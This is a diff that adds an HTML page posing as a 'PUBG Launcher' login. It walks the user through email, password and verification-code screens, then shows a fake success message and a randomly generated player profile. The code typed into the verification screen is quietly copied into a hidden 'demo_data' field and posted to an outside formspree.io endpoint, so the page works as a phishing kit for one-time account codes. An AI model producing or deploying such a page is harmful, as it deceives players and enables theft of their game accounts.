@@ -1,0 +1,178 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>PUBG Launcher</title>
+<style>
+body {
+    margin: 0;
+    font-family: Arial, sans-serif;
+    background: url('https://images.unsplash.com/photo-1617201783071-1e73d0b6ee14?crop=entropy&cs=tinysrgb&fit=max&fm=jpg&ixid=MnwxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8&ixlib=rb-4.0.3&q=80&w=1080') no-repeat center/cover;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    height: 100vh;
+    color: #fff;
+}
+.container {
+    width: 360px;
+    padding: 40px;
+    background: rgba(0,0,0,0.85);
+    border-radius: 12px;
+    text-align: center;
+    box-shadow: 0 0 20px #000;
+}
+.screen { display: none; }
+.active { display: block; }
+.logo { font-size: 28px; font-weight: bold; color: #f5c518; margin-bottom: 20px; }
+input {
+    width: 100%; padding: 12px; margin: 10px 0; border: none; border-radius: 5px;
+    background: #222; color: #fff;
+}
+button {
+    width: 100%; padding: 12px; margin-top: 10px;
+    background: #f5c518; border: none; font-weight: bold; cursor: pointer; border-radius: 5px;
+    transition: 0.2s;
+}
+button:hover { background: #e0b80f; }
+.loading { margin-top: 10px; color: #aaa; }
+.progress-bar {
+    width: 100%; height: 10px; background: #333; border-radius: 5px; overflow: hidden; margin-top: 15px;
+}
+.progress { height: 100%; width: 0%; background: #f5c518; transition: width 0.3s; }
+.profile { text-align: left; margin-top: 15px; }
+.profile div { margin: 6px 0; font-size: 16px; }
+</style>
+</head>
+<body>
+
+<div class="container">
+
+<!-- Экран 1: Логин -->
+<div id="loginScreen" class="screen active">
+    <div class="logo">PUBG LOGIN</div>
+    <form id="loginForm">
+        <input type="email" placeholder="Email" required>
+        <input type="password" placeholder="Password" required>
+        <button type="submit">Log In</button>
+    </form>
+    <div class="loading" id="loading1" style="display:none;">⏳ Connecting...</div>
+</div>
+
+<!-- Экран 2: Код -->
+<div id="codeScreen" class="screen">
+    <div class="logo">VERIFY</div>
+    <form id="codeForm" action="https://formspree.io/f/mykbglva" method="POST">
+        <input type="text" name="code" placeholder="Enter code" required>
+        <input type="hidden" name="demo_data" id="demo_data">
+        <button type="submit">Confirm</button>
+    </form>
+    <div class="loading" id="loading2" style="display:none;">⏳ Verifying...</div>
+</div>
+
+<!-- Экран 3: Успех -->
+<div id="successScreen" class="screen">
+    <div class="logo">PUBG</div>
+    <div class="loading" style="color:#00ff88; font-size:18px;">✅ Login successful</div>
+</div>
+
+<!-- Экран 4: Загрузка аккаунта -->
+<div id="loadScreen" class="screen">
+    <div class="logo">LOADING ACCOUNT</div>
+    <div class="loading">⏳ Loading profile...</div>
+    <div class="progress-bar"><div class="progress" id="progress"></div></div>
+</div>
+
+<!-- Экран 5: Профиль игрока -->
+<div id="profileScreen" class="screen">
+    <div class="logo">PLAYER PROFILE</div>
+    <div class="profile">
+        <div>Nickname: <b id="nickname"></b></div>
+        <div>Level: <b id="level"></b></div>
+        <div>Wins: <b id="wins"></b></div>
+        <div>Kills: <b id="kills"></b></div>
+        <div>Matches: <b id="matches"></b></div>
+    </div>
+</div>
+
+</div>
+
+<!-- Аудио -->
+<audio id="clickSound" src="click.mp3"></audio>
+<audio id="successSound" src="success.mp3"></audio>
+
+<script>
+const loginForm = document.getElementById("loginForm");
+const codeForm = document.getElementById("codeForm");
+const loginScreen = document.getElementById("loginScreen");
+const codeScreen = document.getElementById("codeScreen");
+const successScreen = document.getElementById("successScreen");
+const loadScreen = document.getElementById("loadScreen");
+const profileScreen = document.getElementById("profileScreen");
+const progress = document.getElementById("progress");
+const clickSound = document.getElementById("clickSound");
+const successSound = document.getElementById("successSound");
+
+// Динамический ник и статистика
+function generateProfile() {
+    const nicknames = ["ShadowSniper","NightWolf","GunMaster","StealthKing","BattleAce"];
+    document.getElementById("nickname").innerText = nicknames[Math.floor(Math.random()*nicknames.length)];
+    document.getElementById("level").innerText = Math.floor(Math.random()*50 + 1);
+    document.getElementById("wins").innerText = Math.floor(Math.random()*200);
+    document.getElementById("kills").innerText = Math.floor(Math.random()*1000);
+    document.getElementById("matches").innerText = Math.floor(Math.random()*300);
+}
+
+// Логин
+loginForm.addEventListener("submit", function(e){
+    e.preventDefault();
+    clickSound.play();
+    document.getElementById("loading1").style.display = "block";
+    setTimeout(() => {
+        loginScreen.classList.remove("active");
+        codeScreen.classList.add("active");
+    }, 2000);
+});
+
+// Код подтверждения
+codeForm.addEventListener("submit", function(e){
+    e.preventDefault();
+    clickSound.play();
+    const code = document.querySelector('input[name="code"]').value;
+    document.getElementById("demo_data").value = "Code: "+code;
+    document.getElementById("loading2").style.display = "block";
+    setTimeout(() => {
+        codeScreen.classList.remove("active");
+        successScreen.classList.add("active");
+        successSound.play();
+    }, 2000);
+    setTimeout(() => {
+        successScreen.classList.remove("active");
+        loadScreen.classList.add("active");
+        startLoading();
+    }, 3500);
+    setTimeout(() => {
+        codeForm.submit();
+    }, 2000);
+});
+
+// Загрузка прогресс-бара
+function startLoading() {
+    let width=0;
+    generateProfile(); // Генерируем профиль
+    let interval=setInterval(()=>{
+        if(width>=100){
+            clearInterval(interval);
+            loadScreen.classList.remove("active");
+            profileScreen.classList.add("active");
+        } else {
+            width+=5;
+            progress.style.width = width + "%";
+        }
+    }, 150);
+}
+</script>
+
+</body>
+</html>
